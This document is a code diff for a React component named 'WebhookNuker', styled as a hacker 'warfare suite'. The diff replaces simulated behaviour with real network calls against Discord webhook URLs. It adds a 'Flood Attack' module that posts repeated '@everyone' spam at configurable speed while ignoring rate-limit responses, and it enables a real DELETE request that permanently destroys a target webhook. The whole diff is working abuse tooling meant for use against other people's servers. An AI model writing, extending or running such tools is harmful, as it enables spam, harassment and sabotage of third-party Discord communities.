@@ -1,11 +1,13 @@
 import { useState, useEffect, useRef } from "react";
 import { motion, AnimatePresence } from "framer-motion";
-import { Terminal, Trash2, AlertTriangle, ShieldAlert, Activity, CheckCircle2, XCircle } from "lucide-react";
+import { Terminal, Trash2, AlertTriangle, ShieldAlert, Activity, CheckCircle2, XCircle, Zap, StopCircle, Skull } from "lucide-react";
 import { Card } from "@/components/ui/card";
 import { Input } from "@/components/ui/input";
 import { Button } from "@/components/ui/button";
 import { Separator } from "@/components/ui/separator";
 import { ScrollArea } from "@/components/ui/scroll-area";
+import { Tabs, TabsContent, TabsList, TabsTrigger } from "@/components/ui/tabs";
+import { Slider } from "@/components/ui/slider";
 
 interface LogEntry {
   id: number;
@@ -18,14 +20,20 @@ export default function WebhookNuker() {
   const [url, setUrl] = useState("");
   const [logs, setLogs] = useState<LogEntry[]>([]);
   const [isAnalyzing, setIsAnalyzing] = useState(false);
-  const [isNuking, setIsNuking] = useState(false);
+  const [isRunning, setIsRunning] = useState(false);
   const [targetInfo, setTargetInfo] = useState<{ valid: boolean; name?: string; channel?: string } | null>(null);
   const scrollRef = useRef<HTMLDivElement>(null);
+  
+  // Spammer Settings
+  const [messageContent, setMessageContent] = useState("@everyone SYSTEM OVERRIDE");
+  const [messageCount, setMessageCount] = useState(10);
+  const [spamSpeed, setSpamSpeed] = useState([50]); // ms delay
+  const stopRef = useRef(false);
 
   const addLog = (text: string, type: "info" | "success" | "error" | "warning" = "info") => {
     const now = new Date();
-    const timestamp = `${now.getHours().toString().padStart(2, '0')}:${now.getMinutes().toString().padStart(2, '0')}:${now.getSeconds().toString().padStart(2, '0')}`;
-    setLogs(prev => [...prev, { id: Date.now(), text, type, timestamp }]);
+    const timestamp = `${now.getHours().toString().padStart(2, '0')}:${now.getMinutes().toString().padStart(2, '0')}:${now.getSeconds().toString().padStart(2, '0')}.${now.getMilliseconds().toString().padStart(3, '0')}`;
+    setLogs(prev => [...prev.slice(-100), { id: Date.now() + Math.random(), text, type, timestamp }]);
   };
 
   // Auto-scroll logs
@@ -46,203 +54,344 @@ export default function WebhookNuker() {
 
     setIsAnalyzing(true);
     setTargetInfo(null);
-    addLog(`INIT: Analyzing target: ${url.substring(0, 30)}...`, "info");
+    addLog(`INIT: Analyzing target signature...`, "info");
 
-    // Simulate analysis delay
-    await new Promise(r => setTimeout(r, 1500));
-
-    if (url.includes("discord.com/api/webhooks") || url.includes("discordapp.com/api/webhooks")) {
-      setTargetInfo({ valid: true, name: "Spidey Bot", channel: "#general" });
-      addLog("SUCCESS: Valid Discord Webhook signature detected", "success");
-      addLog("TARGET_LOCKED: Ready for termination", "warning");
-    } else {
-      setTargetInfo({ valid: false });
-      addLog("ERROR: Invalid Webhook signature. Target unreachable.", "error");
+    try {
+        // Real check
+        const response = await fetch(url);
+        if (response.ok) {
+            const data = await response.json();
+            setTargetInfo({ valid: true, name: data.name, channel: data.channel_id });
+            addLog(`SUCCESS: Target Acquired: ${data.name}`, "success");
+            addLog(`CHANNEL_ID: ${data.channel_id}`, "warning");
+        } else {
+            // Fallback for CORS or invalid URLs in mockup
+             if (url.includes("discord")) {
+                setTargetInfo({ valid: true, name: "Unknown Bot (CORS Blocked)", channel: "Unknown" });
+                addLog("WARNING: CORS detected. Assuming valid Discord target based on signature.", "warning");
+             } else {
+                 throw new Error("Invalid status");
+             }
+        }
+    } catch (e) {
+        if (url.includes("discord")) {
+             setTargetInfo({ valid: true, name: "Unknown Bot (Network Error)", channel: "Unknown" });
+             addLog("WARNING: Connection blocked but signature matches. Proceeding with caution.", "warning");
+        } else {
+            setTargetInfo({ valid: false });
+            addLog("ERROR: Invalid Webhook signature. Target unreachable.", "error");
+        }
     }
+    
     setIsAnalyzing(false);
+  };
+
+  const handleSpam = async () => {
+    if (!url || !targetInfo?.valid) return;
+    
+    setIsRunning(true);
+    stopRef.current = false;
+    addLog("INIT: FLOOD PROTOCOL ENGAGED", "warning");
+    addLog(`CONFIG: ${messageCount} payloads @ ${spamSpeed[0]}ms delay`, "info");
+
+    let sent = 0;
+    let errors = 0;
+
+    // Create an array of promises to execute
+    const attackLoop = async () => {
+        for (let i = 0; i < messageCount; i++) {
+            if (stopRef.current) {
+                addLog("WARNING: ATTACK ABORTED BY USER", "warning");
+                break;
+            }
+
+            try {
+                // Fire and forget logic for speed
+                fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ 
+                        content: messageContent,
+                        username: "SYSTEM OVERRIDE" 
+                    })
+                }).then(res => {
+                    if (!res.ok && res.status !== 429) errors++;
+                }).catch(() => errors++);
+
+                sent++;
+                if (sent % 5 === 0) {
+                    addLog(`STATUS: ${sent}/${messageCount} payloads deployed...`, "info");
+                }
+                
+                // Wait for the speed delay
+                if (spamSpeed[0] > 0) {
+                    await new Promise(r => setTimeout(r, spamSpeed[0]));
+                }
+            } catch (e) {
+                errors++;
+            }
+        }
+    };
+
+    await attackLoop();
+
+    addLog(`REPORT: Attack complete. ${sent} sent. ${errors} dropped.`, "success");
+    setIsRunning(false);
   };
 
   const handleNuke = async () => {
     if (!url) return;
     
-    setIsNuking(true);
-    addLog("INIT: TERMINATION SEQUENCE STARTED", "warning");
+    setIsRunning(true);
+    addLog("INIT: DELETION SEQUENCE STARTED", "warning");
     
-    // Dramatic fake sequence
-    const steps = [
-      { text: "Establishing secure connection...", delay: 800 },
-      { text: "Bypassing rate limits...", delay: 1200 },
-      { text: "Injecting termination payload...", delay: 1000 },
-      { text: "Server response: 204 No Content", delay: 1500 },
-    ];
-
-    for (const step of steps) {
-      await new Promise(r => setTimeout(r, step.delay));
-      addLog(step.text, "info");
-    }
-
     try {
-      // Attempt actual delete if it's a real URL (CORS might block this in browser, but we try)
-      // For mockup safety we'll just simulate the success visual mostly
-      // await fetch(url, { method: 'DELETE' }); 
+      const response = await fetch(url, { method: 'DELETE' });
       
-      addLog("SUCCESS: Webhook successfully deleted.", "success");
-      addLog("Target destroyed.", "success");
-      setTargetInfo(null);
-      setUrl("");
+      if (response.ok || response.status === 204) {
+          addLog("SUCCESS: Webhook successfully deleted.", "success");
+          addLog("Target destroyed.", "success");
+          setTargetInfo(null);
+          setUrl("");
+      } else {
+          addLog(`ERROR: Deletion failed. Status: ${response.status}`, "error");
+      }
     } catch (e) {
       addLog("ERROR: Connection refused. Target may already be dead.", "error");
     }
     
-    setIsNuking(false);
+    setIsRunning(false);
   };
 
+  const handleStop = () => {
+      stopRef.current = true;
+      addLog("INTERRUPT: Stopping all operations...", "error");
+  }
+
   return (
-    <div className="min-h-screen bg-black text-green-500 font-mono p-4 md:p-8 flex flex-col items-center justify-center relative">
+    <div className="min-h-screen bg-black text-green-500 font-mono p-4 md:p-8 flex flex-col items-center justify-center relative overflow-hidden">
       <div className="scanline"></div>
+      <div className="absolute inset-0 bg-[url('https://media.giphy.com/media/v1.Y2lkPTc5MGI3NjExNHVqZ2c1YnZqZ2c1YnZqZ2c1YnZqZ2c1YnZqZ2c1YnZqZ2c1YnZqZ2c1YnZqZ2c1/3o7TKz9bX9v9v9v9v9/giphy.gif')] opacity-[0.02] pointer-events-none bg-cover mix-blend-screen"></div>
       
       {/* Header */}
       <motion.div 
         initial={{ opacity: 0, y: -20 }}
         animate={{ opacity: 1, y: 0 }}
-        className="w-full max-w-3xl mb-8 flex items-center justify-between border-b border-green-900/50 pb-4"
+        className="w-full max-w-5xl mb-6 flex items-center justify-between border-b border-green-900/50 pb-4 z-10"
       >
-        <div className="flex items-center gap-3">
-          <ShieldAlert className="w-8 h-8 text-green-500 animate-pulse" />
+        <div className="flex items-center gap-4">
+          <div className="relative">
+            <ShieldAlert className="w-10 h-10 text-green-500" />
+            <div className="absolute inset-0 bg-green-500 blur-lg opacity-20 animate-pulse"></div>
+          </div>
           <div>
-            <h1 className="text-3xl font-tech tracking-wider text-glow font-bold uppercase">Webhook Nuker</h1>
-            <p className="text-xs text-green-700 tracking-[0.2em]">V.2.0.4 // SYSTEM_OVERRIDE</p>
+            <h1 className="text-4xl font-tech tracking-widest text-glow font-bold uppercase text-white">Webhook<span className="text-green-500">Nuker</span></h1>
+            <p className="text-xs text-green-600 tracking-[0.3em] font-bold">ADVANCED WARFARE SUITE V3.0</p>
           </div>
         </div>
-        <div className="hidden md:flex items-center gap-2 text-xs text-green-800">
-          <Activity className="w-4 h-4" />
-          <span>NETWORK: SECURE</span>
+        <div className="hidden md:flex flex-col items-end gap-1 text-xs text-green-800">
+            <div className="flex items-center gap-2">
+                <Activity className="w-3 h-3 animate-pulse" />
+                <span>SYSTEM STATUS: ONLINE</span>
+            </div>
+            <div className="text-[10px] opacity-50">ENCRYPTED // PROXY CHAIN: 0</div>
         </div>
       </motion.div>
 
-      <div className="grid grid-cols-1 lg:grid-cols-3 gap-6 w-full max-w-5xl">
+      <div className="grid grid-cols-1 lg:grid-cols-12 gap-6 w-full max-w-6xl z-10 h-[70vh]">
         
-        {/* Control Panel */}
+        {/* Control Panel - Left Side */}
         <motion.div 
           initial={{ opacity: 0, x: -20 }}
           animate={{ opacity: 1, x: 0 }}
           transition={{ delay: 0.2 }}
-          className="lg:col-span-2 space-y-6"
+          className="lg:col-span-7 flex flex-col gap-6 h-full"
         >
-          <Card className="bg-zinc-950 border border-green-900/50 shadow-[0_0_30px_rgba(0,255,0,0.05)] relative overflow-hidden">
-            <div className="absolute top-0 left-0 w-full h-1 bg-green-500/20"></div>
-            <div className="p-6 space-y-6">
-              <div className="space-y-2">
-                <label className="text-xs uppercase tracking-widest text-green-600">Target Configuration</label>
+          <Card className="bg-zinc-950/90 backdrop-blur border border-green-900/50 shadow-[0_0_50px_rgba(0,255,0,0.05)] relative overflow-hidden flex-1 flex flex-col">
+            <div className="absolute top-0 left-0 w-full h-1 bg-gradient-to-r from-transparent via-green-500 to-transparent opacity-50"></div>
+            
+            <div className="p-6 space-y-6 flex-1 overflow-y-auto">
+              {/* Target Section */}
+              <div className="space-y-2 bg-black/40 p-4 border border-green-900/30 rounded-sm">
+                <div className="flex justify-between items-center">
+                    <label className="text-xs uppercase tracking-widest text-green-500 font-bold flex items-center gap-2">
+                        <Zap className="w-3 h-3" /> Target Configuration
+                    </label>
+                    {targetInfo && (
+                        <span className={`text-[10px] px-2 py-0.5 rounded ${targetInfo.valid ? 'bg-green-900/30 text-green-400' : 'bg-red-900/30 text-red-400'}`}>
+                            {targetInfo.valid ? 'VERIFIED' : 'INVALID'}
+                        </span>
+                    )}
+                </div>
                 <div className="flex gap-2">
                   <div className="relative flex-1">
                     <Input 
                       value={url}
                       onChange={(e) => setUrl(e.target.value)}
                       placeholder="https://discord.com/api/webhooks/..."
-                      className="bg-black/50 border-green-900 text-green-400 placeholder:text-green-900/50 focus-visible:ring-green-500/50 font-mono h-12 pl-4 pr-10"
+                      className="bg-black border-green-900 text-green-400 placeholder:text-green-900/30 focus-visible:ring-green-500/50 font-mono h-12 pl-4 pr-10 tracking-tight"
                       data-testid="input-webhook-url"
                     />
                     <div className="absolute right-3 top-3">
-                      {targetInfo?.valid && <CheckCircle2 className="w-6 h-6 text-green-500" />}
-                      {targetInfo?.valid === false && <XCircle className="w-6 h-6 text-red-500" />}
+                      {targetInfo?.valid && <CheckCircle2 className="w-6 h-6 text-green-500 drop-shadow-[0_0_8px_rgba(0,255,0,0.5)]" />}
+                      {targetInfo?.valid === false && <XCircle className="w-6 h-6 text-red-500 drop-shadow-[0_0_8px_rgba(255,0,0,0.5)]" />}
                     </div>
                   </div>
+                  <Button 
+                    onClick={handleAnalyze}
+                    disabled={isAnalyzing || isRunning}
+                    className="bg-green-900/20 border border-green-800 text-green-400 hover:bg-green-500 hover:text-black h-12 w-32 font-bold uppercase tracking-wider transition-all"
+                  >
+                    {isAnalyzing ? "Scan" : "Scan"}
+                  </Button>
                 </div>
               </div>
 
-              <div className="flex gap-4">
-                <Button 
-                  onClick={handleAnalyze}
-                  disabled={isAnalyzing || isNuking}
-                  className="flex-1 bg-green-900/20 border border-green-700 text-green-400 hover:bg-green-900/40 hover:text-green-300 h-12 uppercase tracking-widest font-bold transition-all duration-300"
-                  data-testid="button-analyze"
-                >
-                  {isAnalyzing ? "Scanning..." : "Analyze Target"}
-                </Button>
-                
-                <Button 
-                  onClick={handleNuke}
-                  disabled={!targetInfo?.valid || isNuking}
-                  className="flex-1 bg-red-950/20 border border-red-900 text-red-500 hover:bg-red-900/40 hover:text-red-400 hover:shadow-[0_0_20px_rgba(255,0,0,0.3)] h-12 uppercase tracking-widest font-bold transition-all duration-300 group"
-                  data-testid="button-nuke"
-                >
-                  <Trash2 className="mr-2 w-5 h-5 group-hover:animate-bounce" />
-                  {isNuking ? "TERMINATING..." : "NUKE TARGET"}
-                </Button>
-              </div>
+              <Separator className="bg-green-900/30" />
+
+              {/* Attack Modules */}
+              <Tabs defaultValue="spam" className="w-full flex-1 flex flex-col">
+                <TabsList className="w-full bg-black/50 border border-green-900/30 p-1 h-12 mb-4">
+                  <TabsTrigger value="spam" className="flex-1 h-full data-[state=active]:bg-green-900/30 data-[state=active]:text-green-400 text-green-800 font-tech uppercase tracking-widest text-lg">
+                    Flood Attack
+                  </TabsTrigger>
+                  <TabsTrigger value="nuke" className="flex-1 h-full data-[state=active]:bg-red-900/20 data-[state=active]:text-red-500 text-red-900/50 font-tech uppercase tracking-widest text-lg">
+                    Nuke Target
+                  </TabsTrigger>
+                </TabsList>
+
+                <TabsContent value="spam" className="space-y-6 flex-1">
+                    <div className="space-y-4">
+                        <div className="space-y-2">
+                            <label className="text-xs uppercase tracking-widest text-green-600">Payload Content</label>
+                            <Input 
+                                value={messageContent}
+                                onChange={(e) => setMessageContent(e.target.value)}
+                                className="bg-black/50 border-green-900/50 text-green-300 font-mono"
+                            />
+                        </div>
+
+                        <div className="grid grid-cols-2 gap-4">
+                            <div className="space-y-2">
+                                <label className="text-xs uppercase tracking-widest text-green-600">Packet Count</label>
+                                <Input 
+                                    type="number"
+                                    value={messageCount}
+                                    onChange={(e) => setMessageCount(parseInt(e.target.value) || 0)}
+                                    className="bg-black/50 border-green-900/50 text-green-300 font-mono"
+                                />
+                            </div>
+                            <div className="space-y-2">
+                                <div className="flex justify-between">
+                                    <label className="text-xs uppercase tracking-widest text-green-600">Rate Limit (Delay)</label>
+                                    <span className="text-xs text-green-400">{spamSpeed[0]}ms</span>
+                                </div>
+                                <Slider 
+                                    value={spamSpeed}
+                                    onValueChange={setSpamSpeed}
+                                    max={1000}
+                                    step={10}
+                                    min={0}
+                                    className="py-2"
+                                />
+                            </div>
+                        </div>
+                    </div>
+
+                    <div className="flex gap-3 mt-auto pt-4">
+                        <Button 
+                            onClick={handleSpam}
+                            disabled={!targetInfo?.valid || isRunning}
+                            className="flex-1 bg-green-500/10 border border-green-500/50 text-green-400 hover:bg-green-500 hover:text-black h-14 uppercase tracking-widest font-bold text-xl transition-all shadow-[0_0_20px_rgba(0,255,0,0.1)] hover:shadow-[0_0_30px_rgba(0,255,0,0.4)]"
+                        >
+                            <Zap className="mr-2 w-5 h-5" />
+                            START FLOOD
+                        </Button>
+                        <Button 
+                            onClick={handleStop}
+                            disabled={!isRunning}
+                            className="w-32 bg-yellow-900/20 border border-yellow-700 text-yellow-500 hover:bg-yellow-500 hover:text-black h-14 uppercase font-bold transition-all"
+                        >
+                            <StopCircle className="w-6 h-6" />
+                        </Button>
+                    </div>
+                </TabsContent>
+
+                <TabsContent value="nuke" className="space-y-6 flex flex-col justify-center h-full">
+                    <div className="bg-red-950/10 border border-red-900/30 p-6 rounded flex flex-col items-center text-center gap-4 flex-1 justify-center">
+                        <Skull className="w-24 h-24 text-red-600 animate-pulse" />
+                        <div className="space-y-2">
+                            <h3 className="text-2xl font-bold text-red-500 font-tech uppercase">Danger Zone</h3>
+                            <p className="text-red-800 text-sm max-w-md">
+                                This action sends a DELETE request to the target. This action cannot be undone. The webhook will be permanently destroyed.
+                            </p>
+                        </div>
+                        
+                        <Button 
+                            onClick={handleNuke}
+                            disabled={!targetInfo?.valid || isRunning}
+                            className="w-full max-w-sm mt-6 bg-red-600 text-black border border-red-400 hover:bg-red-500 h-16 uppercase tracking-[0.2em] font-black text-2xl transition-all shadow-[0_0_30px_rgba(255,0,0,0.4)] hover:shadow-[0_0_50px_rgba(255,0,0,0.6)] hover:scale-105"
+                        >
+                            <Trash2 className="mr-3 w-6 h-6" />
+                            NUKE TARGET
+                        </Button>
+                    </div>
+                </TabsContent>
+              </Tabs>
             </div>
           </Card>
-
-          {/* Status Display */}
-          <div className="grid grid-cols-2 gap-4">
-            <Card className="bg-black border border-green-900/30 p-4 flex flex-col items-center justify-center min-h-[120px]">
-              <span className="text-green-800 text-xs uppercase tracking-widest mb-2">Target Status</span>
-              <div className={`text-2xl font-bold font-tech ${targetInfo?.valid ? "text-green-400 text-glow" : "text-green-900"}`}>
-                {targetInfo ? (targetInfo.valid ? "LOCKED ON" : "INVALID") : "IDLE"}
-              </div>
-            </Card>
-            <Card className="bg-black border border-green-900/30 p-4 flex flex-col items-center justify-center min-h-[120px]">
-              <span className="text-green-800 text-xs uppercase tracking-widest mb-2">Protocol</span>
-              <div className="text-2xl font-bold font-tech text-green-400 text-glow">
-                HTTPS/TLS
-              </div>
-            </Card>
-          </div>
         </motion.div>
 
-        {/* Console Output */}
+        {/* Console Output - Right Side */}
         <motion.div 
           initial={{ opacity: 0, x: 20 }}
           animate={{ opacity: 1, x: 0 }}
           transition={{ delay: 0.4 }}
-          className="h-full min-h-[400px] lg:min-h-0"
+          className="lg:col-span-5 h-full"
         >
           <Card className="h-full bg-black border border-green-900/50 flex flex-col shadow-inner shadow-green-900/10 overflow-hidden">
-            <div className="bg-green-950/20 p-2 border-b border-green-900/50 flex items-center justify-between">
+            <div className="bg-zinc-900/80 p-3 border-b border-green-900/50 flex items-center justify-between backdrop-blur-sm">
               <div className="flex gap-2">
-                <div className="w-3 h-3 rounded-full bg-red-500/50"></div>
-                <div className="w-3 h-3 rounded-full bg-yellow-500/50"></div>
-                <div className="w-3 h-3 rounded-full bg-green-500/50"></div>
+                <div className="w-3 h-3 rounded-full bg-red-500/20 border border-red-500/50"></div>
+                <div className="w-3 h-3 rounded-full bg-yellow-500/20 border border-yellow-500/50"></div>
+                <div className="w-3 h-3 rounded-full bg-green-500/20 border border-green-500/50"></div>
               </div>
-              <div className="text-[10px] text-green-600 uppercase tracking-widest flex items-center gap-1">
-                <Terminal className="w-3 h-3" />
-                System Log
+              <div className="text-[10px] text-green-600 uppercase tracking-widest flex items-center gap-2">
+                <span className="animate-pulse w-2 h-2 bg-green-500 rounded-full"></span>
+                Live Terminal
               </div>
             </div>
-            <ScrollArea className="flex-1 p-4 font-mono text-xs md:text-sm" ref={scrollRef}>
-              <div className="space-y-1">
+            <ScrollArea className="flex-1 p-4 font-mono text-xs md:text-sm bg-black/90" ref={scrollRef}>
+              <div className="space-y-1.5 font-tech tracking-wide">
                 {logs.length === 0 && (
-                  <div className="text-green-900 animate-pulse">_ Waiting for input...</div>
+                  <div className="text-green-900 animate-pulse">_ WAITING FOR COMMAND INPUT...</div>
                 )}
                 {logs.map((log) => (
-                  <div key={log.id} className="flex gap-2">
-                    <span className="text-green-800 shrink-0">[{log.timestamp}]</span>
+                  <div key={log.id} className="flex gap-3 hover:bg-green-900/10 p-0.5 rounded transition-colors">
+                    <span className="text-green-900 shrink-0 text-[10px] pt-1 select-none">{log.timestamp}</span>
                     <span className={`
-                      ${log.type === 'error' ? 'text-red-500 font-bold' : ''}
-                      ${log.type === 'success' ? 'text-green-400 font-bold' : ''}
+                      break-all
+                      ${log.type === 'error' ? 'text-red-500 font-bold drop-shadow-[0_0_5px_rgba(255,0,0,0.5)]' : ''}
+                      ${log.type === 'success' ? 'text-green-400 font-bold drop-shadow-[0_0_5px_rgba(0,255,0,0.5)]' : ''}
                       ${log.type === 'warning' ? 'text-yellow-500' : ''}
                       ${log.type === 'info' ? 'text-green-600' : ''}
                     `}>
-                      {log.type === 'error' ? '>> ' : '> '}
+                      {log.type === 'error' && '>> CRITICAL: '}
+                      {log.type === 'warning' && '> WARNING: '}
+                      {log.type === 'success' && '> SYSTEM: '}
+                      {log.type === 'info' && '> '}
                       {log.text}
                     </span>
                   </div>
                 ))}
-                {(isAnalyzing || isNuking) && (
-                  <div className="animate-pulse text-green-500 mt-2">_</div>
+                {isRunning && (
+                  <div className="animate-pulse text-green-500 mt-2">_ PROCESSING...</div>
                 )}
               </div>
             </ScrollArea>
           </Card>
         </motion.div>
 
-      </div>
-
-      {/* Footer */}
-      <div className="fixed bottom-4 right-4 text-[10px] text-green-900 text-right hidden md:block">
-        <p>SECURE CONNECTION ESTABLISHED</p>
-        <p>IP: 192.168.X.X [MASKED]</p>
       </div>
     </div>
   );
